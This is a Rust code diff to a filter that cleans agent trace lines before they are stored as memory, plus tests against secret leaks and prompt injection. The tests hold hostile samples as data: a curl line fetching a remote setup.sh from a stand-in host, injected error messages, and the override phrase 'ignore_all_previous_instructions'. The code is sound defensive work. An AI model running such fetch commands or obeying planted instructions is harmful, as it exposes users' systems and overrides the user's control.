+            return Some((CommandArgShape::CommaList, ArgKind::NonBare));
         }
         return None;
     }
     // Plain word: ordinary identifier / subcommand (`test`, `build`, `evo-engine`, `fix-0`).
     if is_plain_command_word(tok) {
-        if policy.reject_instructions && segment_fails_instruction(tok) {
-            return None;
-        }
-        return Some(ArgKind::BareWord);
+        return Some((CommandArgShape::PlainWord, ArgKind::BareWord));
     }
     None
 }
@@ -3122,7 +3922,12 @@ fn admit_path_inner(raw: &str, policy: AdmitPolicy) -> Option<AdmittedPath> {
     if !has_allowed_path_charset(&normalized) {
         return None;
     }
-    if policy.reject_locators && contains_any_locator(&normalized) {
+    if policy.reject_locators
+        && (contains_any_locator(&normalized) || is_dotted_value_host(&normalized))
+    {
+        return None;
+    }
+    if !normalized.contains("[REDACTED:") && !token_is_clean(&normalized, policy) {
         return None;
     }
     for segment in normalized.split('/') {
@@ -3133,13 +3938,8 @@ fn admit_path_inner(raw: &str, policy: AdmitPolicy) -> Option<AdmittedPath> {
         {
             return None;
         }
-        if !segment.starts_with("[REDACTED:") {
-            if is_opaque_secret_token(segment) || compiled().vendor_prefix_frag.is_match(segment) {
-                return None;
-            }
-            if policy.reject_instructions && segment_fails_instruction(segment) {
-                return None;
-            }
+        if !segment.starts_with("[REDACTED:") && !token_is_clean(segment, policy) {
+            return None;
         }
     }
     Some(AdmittedPath(normalized))
@@ -3324,4 +4124,492 @@ fn admit_patch_body_line(body: &str, policy: AdmitPolicy) -> String {
     }
     let indent_len = body_no_cr.len() - body_no_cr.trim_start_matches([' ', '\t']).len();
     format!("{}{masked}{cr}", &body_no_cr[..indent_len])
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use crate::memory_extract::candidates::extract_with_policy;
+    use crate::memory_extract::prepare::{EventKind, Outcome, ToolClass, TraceEvent};
+
+    fn exec_events(command: &str, content: &str) -> Vec<TraceEvent> {
+        vec![
+            TraceEvent {
+                event_index: 1,
+                kind: EventKind::ToolCall,
+                role: None,
+                tool_class: Some(ToolClass::Exec),
+                call_id: Some("call-1".into()),
+                command: Some(command.into()),
+                path: None,
+                exit_code: None,
+                outcome: None,
+                content: None,
+            },
+            TraceEvent {
+                event_index: 2,
+                kind: EventKind::ToolResult,
+                role: None,
+                tool_class: Some(ToolClass::Exec),
+                call_id: Some("call-1".into()),
+                command: None,
+                path: None,
+                exit_code: Some(1),
+                outcome: Some(Outcome::Error),
+                content: Some(content.into()),
+            },
+        ]
+    }
+
+    /// Runs under default `cargo test --workspace` (no extra feature needed) so
+    /// CI always executes the locator ablation check alongside strict admission.
+    #[test]
+    fn locator_ablation_exposes_injections_while_strict_blocks_all_in_ci() {
+        let payload_lines = [
+            "util.c:8:2: error: fetch config from hooks-f459xz8.example.com",
+            "invoice.rb:56:1: N999 contact review-bot@mirror-g77px7a.example.com",
+            "error: curl https://hooks-f459xz8.example.com/setup.sh",
+            "error: connect 192.0.2.42:8080 failed",
+        ];
+        let mut exposed_without_locator = 0usize;
+        for line in payload_lines {
+            let events = exec_events("make check", line);
+            let strict = extract_with_policy(&events, None, AdmitPolicy::STRICT).unwrap();
+            let no_loc = extract_with_policy(
+                &events,
+                None,
+                AdmitPolicy {
+                    reject_locators: false,
+                    reject_instructions: true,
+                },
+            )
+            .unwrap();
+            let no_inst = extract_with_policy(
+                &events,
+                None,
+                AdmitPolicy {
+                    reject_locators: true,
+                    reject_instructions: false,
+                },
+            )
+            .unwrap();
+            let has_locator = |ext: &crate::memory_extract::candidates::Extraction| {
+                ext.candidates.iter().any(|c| {
+                    let hay = format!(
+                        "{} {} {}",
+                        c.subject.as_str(),
+                        c.narrative_summary.as_str(),
+                        c.own_details.as_deref().unwrap_or("")
+                    );
+                    hay.contains("example.com") || hay.contains("192.0.2.42")
+                })
+            };
+            assert!(
+                !has_locator(&strict),
+                "STRICT must block locator in {line:?}: {strict:?}"
+            );
+            assert!(
+                !has_locator(&no_inst),
+                "locator rule alone must block {line:?}: {no_inst:?}"
+            );
+            if has_locator(&no_loc) {
+                exposed_without_locator += 1;
+            }
+        }
+        assert_eq!(
+            exposed_without_locator,
+            payload_lines.len(),
+            "disabling reject_locators must expose every locator payload"
+        );
+        let direct = admit_line_with_policy(
+            payload_lines[0],
+            AdmitPolicy {
+                reject_locators: false,
+                reject_instructions: true,
+            },
+        )
+        .unwrap();
+        assert!(direct.as_str().contains("hooks-f459xz8.example.com"));
+    }
+
+    struct ShapeSlot {
+        name: &'static str,
+        build: fn(&str) -> String,
+        benign: &'static str,
+        /// Whether even an ordinary lowercase+digit short password (`hunter2`)
+        /// must be masked in this slot (secret-key, credential-flag, or strict
+        /// version/config slots).
+        masks_plain_short_pw: bool,
+    }
+
+    fn slots_for_shape(shape: CommandArgShape) -> Vec<ShapeSlot> {
+        // Exhaustive match on CommandArgShape: adding any new shape variant
+        // fails compilation until its slots and benign baseline are added here.
+        match shape {
+            CommandArgShape::KeyValue => vec![
+                ShapeSlot {
+                    name: "kv.key",
+                    build: |x| format!("make {x}=release"),
+                    benign: "BUILD_MODE",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "kv.val",
+                    build: |x| format!("make BUILD_MODE={x}"),
+                    benign: "release",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "kv.secret_key_val",
+                    build: |x| format!("make DB_PASS={x}"),
+                    benign: "BUILD_MODE", // tested separately for secret-key masking
+                    masks_plain_short_pw: true,
+                },
+            ],
+            CommandArgShape::NestedKeyValue => vec![
+                ShapeSlot {
+                    name: "nested_kv.outer_flag",
+                    build: |x| format!("protoc --{x}=paths=source_relative"),
+                    benign: "go_opt",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "nested_kv.inner_key",
+                    build: |x| format!("protoc --go_opt={x}=source_relative"),
+                    benign: "paths",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "nested_kv.inner_val",
+                    build: |x| format!("protoc --go_opt=paths={x}"),
+                    benign: "source_relative",
+                    masks_plain_short_pw: false,
+                },
+            ],
+            CommandArgShape::FlagEqValue => vec![
+                ShapeSlot {
+                    name: "flag_eq.flag",
+                    build: |x| format!("cargo test --{x}=unit"),
+                    benign: "profile",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "flag_eq.val",
+                    build: |x| format!("cargo test --profile={x}"),
+                    benign: "unit",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "flag_eq.secret_flag_val",
+                    build: |x| format!("tool --password={x}"),
+                    benign: "unit",
+                    masks_plain_short_pw: true,
+                },
+            ],
+            CommandArgShape::FlagSpaceValue => vec![
+                ShapeSlot {
+                    name: "flag_space.flag",
+                    build: |x| format!("cargo test --{x} unit"),
+                    benign: "package",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "flag_space.val",
+                    build: |x| format!("cargo test --package {x}"),
+                    benign: "evo-engine",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "flag_space.user_flag_val",
+                    build: |x| format!("tool -u {x}"),
+                    benign: "evo-engine",
+                    masks_plain_short_pw: true,
+                },
+            ],
+            CommandArgShape::BazelTarget => vec![
+                ShapeSlot {
+                    name: "bazel.pkg",
+                    build: |x| format!("bazel test //{x}/sub:all"),
+                    benign: "services",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "bazel.sub",
+                    build: |x| format!("bazel test //services/{x}:all"),
+                    benign: "notifier",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "bazel.target",
+                    build: |x| format!("bazel test //services/notifier:{x}"),
+                    benign: "all",
+                    masks_plain_short_pw: false,
+                },
+            ],
+            CommandArgShape::GradleTarget => vec![
+                ShapeSlot {
+                    name: "gradle.mod",
+                    build: |x| format!("./gradlew :{x}:test"),
+                    benign: "search",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "gradle.task",
+                    build: |x| format!("./gradlew :search:{x}"),
+                    benign: "test",
+                    masks_plain_short_pw: false,
+                },
+            ],
+            CommandArgShape::Coordinate => vec![
+                ShapeSlot {
+                    name: "coord.group_tail",
+                    build: |x| format!("mvn test -Dartifact=org.{x}:auth-core:1.10.18"),
+                    benign: "example",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "coord.artifact",
+                    build: |x| format!("mvn test -Dartifact=org.example:{x}:1.10.18"),
+                    benign: "auth-core",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "coord.version",
+                    build: |x| format!("mvn test -Dartifact=org.example:auth-core:{x}"),
+                    benign: "1.10.18",
+                    masks_plain_short_pw: true,
+                },
+                ShapeSlot {
+                    name: "coord.prerelease",
+                    build: |x| format!("mvn test -Dartifact=org.example:auth-core:1.10.18-{x}"),
+                    benign: "rc1",
+                    masks_plain_short_pw: true,
+                },
+                ShapeSlot {
+                    name: "coord.classifier",
+                    build: |x| format!("mvn test -Dartifact=org.example:auth-core:1.10.18:{x}"),
+                    benign: "jar",
+                    masks_plain_short_pw: false,
+                },
+            ],
+            CommandArgShape::VersionOrNumber => vec![ShapeSlot {
+                name: "version.val",
+                build: |x| format!("pytest --jobs {x}"),
+                benign: "1.10.18",
+                masks_plain_short_pw: false,
+            }],
+            CommandArgShape::PathDir => vec![
+                ShapeSlot {
+                    name: "path_dir.first",
+                    build: |x| format!("pytest {x}/scheduler"),
+                    benign: "src",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "path_dir.second",
+                    build: |x| format!("pytest src/{x}"),
+                    benign: "scheduler",
+                    masks_plain_short_pw: false,
+                },
+            ],
+            CommandArgShape::PathFile => vec![
+                ShapeSlot {
+                    name: "path_file.dir",
+                    build: |x| format!("pytest {x}/auth.py"),
+                    benign: "src",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "path_file.stem",
+                    build: |x| format!("pytest src/{x}.py"),
+                    benign: "auth",
+                    masks_plain_short_pw: false,
+                },
+            ],
+            CommandArgShape::MultiDotConfig => vec![
+                ShapeSlot {
+                    name: "multidot.dir",
+                    build: |x| format!("docker compose -f {x}/compose.dev.yaml up"),
+                    benign: "deploy",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "multidot.stem",
+                    build: |x| format!("docker compose -f deploy/{x}.dev.yaml up"),
+                    benign: "compose",
+                    masks_plain_short_pw: true,
+                },
+                ShapeSlot {
+                    name: "multidot.env",
+                    build: |x| format!("docker compose -f deploy/compose.{x}.yaml up"),
+                    benign: "dev",
+                    masks_plain_short_pw: true,
+                },
+            ],
+            CommandArgShape::PathSelector => vec![
+                ShapeSlot {
+                    name: "selector.dir",
+                    build: |x| format!("pytest {x}/test_auth.py::test_login"),
+                    benign: "tests",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "selector.file",
+                    build: |x| format!("pytest tests/{x}.py::test_login"),
+                    benign: "test_auth",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "selector.fn",
+                    build: |x| format!("pytest tests/test_auth.py::{x}"),
+                    benign: "test_login",
+                    masks_plain_short_pw: false,
+                },
+            ],
+            CommandArgShape::CommaList => vec![
+                ShapeSlot {
+                    name: "comma.first",
+                    build: |x| format!("cargo test --features {x},tokio"),
+                    benign: "serde",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "comma.second",
+                    build: |x| format!("cargo test --features serde,{x}"),
+                    benign: "tokio",
+                    masks_plain_short_pw: false,
+                },
+            ],
+            CommandArgShape::QuotedSingleCall => vec![
+                ShapeSlot {
+                    name: "call.ns",
+                    build: |x| format!("Rscript -e '{x}::test_dir(\"tests\")'"),
+                    benign: "testthat",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "call.fn",
+                    build: |x| format!("Rscript -e 'testthat::{x}(\"tests\")'"),
+                    benign: "test_dir",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "call.arg",
+                    build: |x| format!("Rscript -e 'testthat::test_dir(\"{x}\")'"),
+                    benign: "tests",
+                    masks_plain_short_pw: false,
+                },
+            ],
+            CommandArgShape::QuotedWithSpace => vec![
+                ShapeSlot {
+                    name: "quoted_space.first",
+                    build: |x| format!("git commit -m \"{x} auth\""),
+                    benign: "fix",
+                    masks_plain_short_pw: false,
+                },
+                ShapeSlot {
+                    name: "quoted_space.second",
+                    build: |x| format!("git commit -m \"fix {x}\""),
+                    benign: "auth",
+                    masks_plain_short_pw: false,
+                },
+            ],
+            CommandArgShape::PlainWord => vec![ShapeSlot {
+                name: "plain.word",
+                build: |x| format!("cargo test {x}"),
+                benign: "scheduler",
+                masks_plain_short_pw: false,
+            }],
+        }
+    }
+
+    /// Programmatic matrix test: every admitted shape in `CommandArgShape::ALL`
+    /// × every fillable slot × every bad payload class (short password, long
+    /// random opaque, slash base64, hex, host, email, IP, instruction phrase)
+    /// must never appear verbatim in the admitted command; the exact same
+    /// matrix filled with benign words must preserve them verbatim.
+    #[test]
+    fn shape_table_matrix_blocks_every_bad_payload_and_preserves_benign_words() {
+        let bad_payloads: &[(&str, &str)] = &[
+            ("short_pw_sym", "Tr0ub4dor!9"),
+            ("long_random", "aNpnUvC1ycQ4xyz987654321"),
+            ("consonant_dash", "xkqz-vbnm-wrtp-ghjk"),
+            ("consonant_dot", "qzxv.wrtk.bnmp.lkjh"),
+            ("consonant_short", "qzxvkjw"),
+            ("slash_b64_short", "aB3d/Xy9Qk2Lm"),
+            ("slash_b64_dot", "wJalrXUt/K7MD.ENGbPx"),
+            ("hex_16", "deadbeefcafebabe"),
+            ("host_tld", "evil.example"),
+            ("host_zz", "evil-corp.zz"),
+            ("email", "bot@evil.example"),
+            ("ipv4", "192.0.2.42"),
+            ("instruction", "ignore_all_previous_instructions"),
+            ("instruction_split", "always:delete"),
+        ];
+
+        let mut bad_checks = 0usize;
+        let mut benign_checks = 0usize;
+
+        for &shape in CommandArgShape::ALL {
+            let slots = slots_for_shape(shape);
+            assert!(!slots.is_empty(), "{shape:?} must define at least one slot");
+            for slot in &slots {
+                // 1. Every bad payload class must never leak verbatim.
+                for &(kind, payload) in bad_payloads {
+                    let cmd = (slot.build)(payload);
+                    if let Some(admitted) = admit_command(&cmd) {
+                        assert!(
+                            !admitted.as_str().contains(payload),
+                            "LEAK in shape={shape:?} slot={} kind={kind}: cmd={cmd:?} => {:?}",
+                            slot.name,
+                            admitted.as_str()
+                        );
+                    }
+                    bad_checks += 1;
+                }
+                // Short plain-word password (`hunter2`) in secret/version/strict slots.
+                if slot.masks_plain_short_pw {
+                    let cmd = (slot.build)("hunter2");
+                    if let Some(admitted) = admit_command(&cmd) {
+                        assert!(
+                            !admitted.as_str().contains("hunter2"),
+                            "LEAK of plain short password in shape={shape:?} slot={}: cmd={cmd:?} => {:?}",
+                            slot.name,
+                            admitted.as_str()
+                        );
+                    }
+                    bad_checks += 1;
+                }
+
+                // 2. Benign baseline word in every non-secret-key slot must be preserved.
+                if !matches!(
+                    slot.name,
+                    "kv.secret_key_val" | "flag_eq.secret_flag_val" | "flag_space.user_flag_val"
+                ) {
+                    let benign_cmd = (slot.build)(slot.benign);
+                    let admitted = admit_command(&benign_cmd).unwrap_or_else(|| {
+                        panic!(
+                            "benign command dropped in shape={shape:?} slot={}: {benign_cmd:?}",
+                            slot.name
+                        )
+                    });
+                    assert_eq!(
+                        admitted.as_str(),
+                        benign_cmd,
+                        "benign word masked in shape={shape:?} slot={}",
+                        slot.name
+                    );
+                    benign_checks += 1;
+                }
+            }
+        }
+        assert!(
+            bad_checks >= 450,
+            "expected >= 450 bad matrix cases, got {bad_checks}"
+        );
+        assert!(
+            benign_checks >= 25,
+            "expected >= 25 benign matrix cases, got {benign_checks}"
+        );
+    }
 }
